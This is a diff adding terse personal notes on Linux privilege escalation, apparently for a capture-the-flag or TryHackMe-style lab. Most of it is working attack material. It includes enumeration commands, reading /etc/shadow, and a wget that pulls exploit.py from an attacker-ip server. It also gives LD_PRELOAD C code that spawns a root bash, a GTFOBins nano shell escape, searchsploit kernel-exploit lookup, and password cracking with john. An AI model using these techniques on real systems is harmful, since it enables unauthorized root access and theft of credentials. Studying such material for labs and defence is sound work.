@@ -1,0 +1,139 @@
+Linux Escalation
+hostname
+uname -a
+cat /proc/version
+cat /etc/issue
+ps
+ps aux
+ps axjf
+ps -A
+env
+sudo -l
+ls -la (for hidden files)
+id
+cat /etc/passwd
+cat /etc/passwd | cut -d ":" -f 1
+cat /etc/passwd | grep home 
+cat /etc/shadow
+history
+ifconfig
+ip route
+netstat
+netstat -a
+netstat -at (or) netstat -au
+netstat -l
+netstat -s
+netstat -ts
+netstat -us
+netstat -tp
+netstat -ltp
+netstat -i
+netstat -ano (a--> Display all sockets , -n --> Do not resolve names , -o --> Display timers)
+find . -name flag1.txt
+find /home -name flag1.txt
+find / -type d -name config
+find / -type f -perm 0777
+find / -perm a=x
+find /home -user frank 
+find / -mtime 10
+find / -atime 10
+find / -cmin -60
+find / -amin -60 
+find / -size 50M
+find / -size +100M 
+find / -size +100M -type f 2>/dev/null ( -type f 2>/dev/null --> for errors to redirect /dev/null)
+find / -writeable -type d 2>/dev/null
+find / -perm -222 -type d 2>/dev/null
+find / -perm -o w -type d 2>/dev/null
+find / -perm -o x -type d 2>/dev/null
+
+for development tools and supported lang
+find / -name perl*
+find / -name python*
+find / -name gcc*
+find / -perm -u=s -type f 2>/dev/null
+
+for automating the enumeration
+LinPeas: https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/linPEAS
+LinEnum: https://github.com/rebootuser/LinEnum
+LES (Linux Exploit Suggester): https://github.com/mzet-/linux-exploit-suggester
+Linux Smart Enumeration: https://github.com/diego-treitos/linux-smart-enumeration
+Linux Priv Checker: https://github.com/linted/linuxprivchecker
+
+
+
+1. Hosting the File with Python’s SimpleHTTPServer
+python -m SimpleHTTPServer 8000
+python -m http.server 80
+python -m http.server 8000
+2. Downloading the File on the Target System using wget
+wget http://<attacker-ip>:8000/exploit.py
+
+
+kernel exploitation steps
+first use /proc/version to find the version 
+then use exploit db or searchsploit to search exploit for the kernel version and then happy exploit
+or use https://www.cvedetails.com/ (for exploits finding) 
+but know it is verified or not 
+by 
+in searchsploit command line 
+sudo apt update && sudo apt -y install exploitdb
+searchsploit -u (for updating)
+searchsploit windows oracle ( for finding exploit in windows machine with oracle stuff)
+searchsploit -m 44553 ( for all info realted explit 44553 means windows oracle exploit)
+searchsploit 44553 -examine (for examine)
+searchsploit –exclude “PoC” ( for excluding things)
+
+
+
+
+
+
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+
+void _init() {
+unsetenv("LD_PRELOAD");
+setgid(0);
+setuid(0);
+system("/bin/bash");
+}
+
+--> for env_keep+=LD_PRELOAD in sudo -l command
+
+gcc -fPIC -shared -o shell.so shell.c -nostartfiles
+
+sudo LD_PRELOAD=/home/user/ldpreload/shell.so find
+
+
+
+expliting the sudo cat /etc/shadow 
+id
+the go to https://gtfobins.github.io/
+then +sudo on the site with nano 
+then use expoit given on the site like
+
+nano
+^R^X
+reset; sh 1>&0 2>&0 
+
+
+
+suid
+
+find / -type f -perm -04000 -ls 2>/dev/null
+
+base64 /etc/passwd | base64 --decode
+base64 /etc/shadow | base64 --decode
+unshadow passwd.txt shadow.txt > passwords.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt passwords.txt
+
+openssl passwd -1 -salt THM password1
+
+
+
+ getcap -r / 2>/dev/null
+ ls -l /usr/bin/vim
+ ls -l /home/alper/vim
+id
